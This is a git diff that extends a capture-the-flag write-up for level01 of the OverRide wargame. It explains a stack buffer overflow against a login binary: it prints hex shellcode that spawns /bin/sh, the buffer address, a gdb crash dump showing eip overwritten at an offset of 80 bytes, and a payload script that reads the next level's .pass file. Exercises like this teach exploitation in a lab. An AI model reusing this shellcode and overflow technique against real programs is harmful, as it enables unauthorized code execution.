@@ -142,11 +142,11 @@ dat_wil
 ```
 The password check does not provide any shell or print of the necessary .pass content fo go to the next level.
 
-Using the vulnerability that the user inputs are not sanatized and we can overflow the buffer, a shellcode injection and return value modification to execute this shell will be the necessary approach.
+Using the vulnerability that the user inputs are not sanatized and we can overflow the buffer, a shellcode injection and pointer modification to execute this shell will be the necessary approach.
 
 ## shellcode injection
 
-The variable where the user input for the username is written to can be up to 100 bytes.
+fgets writes up to 100 bytes from the user input into the variable `a_user_name`.
 The username verification only checks for the first 7 characters and does not contain a length check for the user input. 
 That makes this user input a suitable place to put the shellcode `\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80` which with 23 bytes is short enough to fit into the limit of 100 bytes, even when concatenating the necessary username `dat_wil` infront of it to pass the username verification.
 
@@ -158,13 +158,52 @@ From the dissassembled code
 8048521:    c7 04 24 40 a0 04 08     movl   $0x804a040,(%esp)
 8048528:    e8 43 fe ff ff           call   8048370 <fgets@plt>
 ```
-we know that the address of th euser input is written into `0x804a040`. As the required string to pass the validation has the length of 7 bytes, we simply need to add this value and we obtain `0x804a047`.
+we know that the address of the first user input is written into `0x804a040`. As the required string to pass the validation has the length of 7 bytes, we simply need to add this value and we obtain `0x804a047`.
+
+## Pointer modification
+
+The second user input is stored in a variable, that only can hold 64 bytes, but the fgets takes up to 100 bytes from the user input. This gives us the possibility to overflow the memory.
+In gdb we can check, how we can overwerite the stored address pointers for the respective run:
+
+```gdb
+level01@OverRide:~$ gdb -q ./level01 
+Reading symbols from /home/users/level01/level01...(no debugging symbols found)...done.
+(gdb) run
+Starting program: /home/users/level01/level01 
+********* ADMIN LOGIN PROMPT *********
+Enter Username: dat_wil
+verifying username....
+
+Enter Password: 
+aaaabbbbccccddddeeeeffffgggghhhhiiiijjjjkkkkllllmmmmnnnnooooppppqqqqrrrrssssttttuuuuvvvvwwwwxxxxyyyyzzzz
+nope, incorrect password...
 
 
+Program received signal SIGSEGV, Segmentation fault.
+0x75757575 in ?? ()
+(gdb) i r
+eax            0x1	1
+ecx            0xffffffff	-1
+edx            0xf7fd08b8	-134412104
+ebx            0x72727272	1920103026
+esp            0xffffd710	0xffffd710
+ebp            0x74747474	0x74747474
+esi            0x0	0
+edi            0x73737373	1936946035
+eip            0x75757575	0x75757575
+eflags         0x10286	[ PF SF IF RF ]
+cs             0x23	35
+ss             0x2b	43
+ds             0x2b	43
+es             0x2b	43
+fs             0x0	0
+gs             0x63	99
+```
 
-## return value modification
+We can directly see that we were able to overwrite certain registers (ebx with `r`, edi with `s`, ebp with `t` and eip with `u`).
 
-
+If we can put our shellcode address into the eip, which is the pointer for the next instrauction, we can open our shell.
+The necessary offset is 80 bytes.
 
 # Payload
 
@@ -179,6 +218,9 @@ time.sleep(0.5); \
 sys.stdout.write(input2 + "\n"); \
 sys.stdout.flush()'; cat) | ./level01
 ```
+
+input1 contains the string to bypass the username verification and a shellcode to spawn a shell.
+input2 contains the offfset to override the instruction pointer eip and the address to our injected shellcode.
 
 ```bash
 cat /home/users/level02/.pass
